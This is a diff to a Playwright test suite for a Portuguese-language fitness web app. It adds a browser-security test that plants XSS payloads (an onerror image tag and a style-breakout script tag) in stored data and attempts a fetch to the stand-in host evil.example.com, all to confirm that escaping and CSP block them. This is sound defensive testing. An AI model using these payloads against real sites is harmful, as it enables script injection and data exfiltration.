@@ -4,7 +4,7 @@ const { chromium } = require('playwright');
 const http = require('http'), fs = require('fs'), path = require('path');
 const startMock = require('./mock-server.cjs');
 const AXE = fs.readFileSync(require.resolve('axe-core/axe.min.js'), 'utf8');
-async function axeScan(p) { await p.addScriptTag({ content: AXE }); return p.evaluate(async () => (await axe.run(document, { resultTypes: ['violations'] })).violations.filter(v => ['serious', 'critical'].includes(v.impact)).map(v => v.id + ': ' + v.nodes.slice(0, 2).map(n => n.target.join(' ')).join(' | '))); }
+async function axeScan(p) { await p.evaluate(AXE); return p.evaluate(async () => (await axe.run(document, { resultTypes: ['violations'] })).violations.filter(v => ['serious', 'critical'].includes(v.impact)).map(v => v.id + ': ' + v.nodes.slice(0, 2).map(n => n.target.join(' ')).join(' | '))); }
 const ROOT = path.join(__dirname, '..');
 const SEC = (JSON.parse(fs.readFileSync(path.join(ROOT, 'vercel.json'), 'utf8')).headers.find(h => h.source === '/(.*)') || { headers: [] }).headers.reduce((o, h) => (o[h.key] = h.value, o), {});
 const M = 'http://localhost:8770/', R = 'http://localhost:8771/';
@@ -34,7 +34,7 @@ function staticServer(port) {
 }
 
 async function page(b, opts = {}) {
-  const c = await b.newContext({ viewport: { width: 1280, height: 900 }, serviceWorkers: 'block', ...opts });
+  const c = await b.newContext({ viewport: { width: 1280, height: 900 }, serviceWorkers: 'block', ...opts }); // todos os testes rodam com a CSP real do site
   const p = await c.newPage(); p.errs = [];
   p.on('pageerror', e => p.errs.push(e.message)); p.cons = [];
   p.on('console', m => { if (m.type() !== 'log') p.cons.push(m.type() + ': ' + m.text()); });
@@ -334,6 +334,21 @@ async function page(b, opts = {}) {
       const q = await page(b); await user(q, { email: 'nutri2@teste.com', id: 'id-n2', name: 'N2' }); await q.goto(M + '#nutricao'); await q.waitForSelector('[data-a=nutriok]', { timeout: 8000 }); await q.click('[data-a=nutriok]'); await q.waitForTimeout(200);
       ok((await q.textContent('#view')).includes('Faltam alguns dados'), 'sem peso/altura/idade, pede para preencher em Corpo');
       ok(!p.errs.length && !q.errs.length, 'sem erros de JavaScript ' + p.errs.concat(q.errs).join(' | ')); }
+
+    console.log('Segurança no navegador (XSS e CSP)');
+    { const pay = '<img src=x onerror="window.__xss=9">';
+      const p = await page(b); await p.addInitScript(x => { if (!localStorage.getItem('mockuser')) { localStorage.setItem('mockuser', JSON.stringify({ email: 'xss@teste.com', id: 'id-xss', name: x })); localStorage.setItem('ft-state', JSON.stringify({ gyms: [x, 'Smart Fit'], gym: x, gymCol: { [x]: 'red;}</style><script>window.__xss=8</script>' }, perfil: { obj: 'hip', dias: 4, meses: 0, nivel: 'int', sit: 'ativo', onb: true, tour: true, inicio: '2026-11-20' } })); localStorage.setItem('ft-logs', JSON.stringify([{ id: 'x1', date: new Date().toISOString().slice(0, 10), sid: 0, letra: '<b>A', nome: x, gym: x, nota: x, dur: 30, ex: [] }])); } }, pay);
+      for (const r of ['hoje', 'plano', 'progresso', 'corpo', 'nutricao', 'admin']) { await p.goto(M + '#' + r); await p.waitForTimeout(500); }
+      const hit = await p.evaluate(() => window.__xss);
+      ok(hit === undefined, 'nomes de academia, notas, treinos, mensagens e usuários maliciosos não executam código (XSS) ' + (hit || ''));
+      ok(!(await p.$('img[src=x]')), 'HTML injetado aparece como texto, não vira elemento');
+      const csp = await p.evaluate(() => { const sc = document.createElement('script'); sc.textContent = 'window.__csp=1'; document.head.appendChild(sc); return window.__csp; });
+      ok(csp === undefined, 'política de segurança (CSP) bloqueia script injetado mesmo se escapar do filtro');
+      const sp = (JSON.parse(fs.readFileSync(path.join(ROOT, 'vercel.json'), 'utf8')).headers[0].headers.find(h => h.key === 'Content-Security-Policy').value.match(/script-src [^;]*/) || [''])[0];
+      ok(!/unsafe-inline|unsafe-eval/.test(sp) && /sha256-/.test(sp), 'CSP sem unsafe-inline nem unsafe-eval nos scripts (só os scripts do app, por hash)');
+      const fr = await p.evaluate(() => fetch('https://evil.example.com/x').then(() => 'saiu', () => 'bloqueado'));
+      ok(fr === 'bloqueado', 'app não consegue enviar dados para outros sites (connect-src)');
+      ok(!p.errs.filter(e => !/Content Security Policy|eval/i.test(e)).length, 'sem erros de JavaScript ' + p.errs.join(' | ')); }
 
     console.log('App Android (Google Play): sem preço nem pagamento');
     { const p = await page(b); await p.goto(M + '?app=android'); await p.waitForSelector('.hero', { timeout: 8000 });
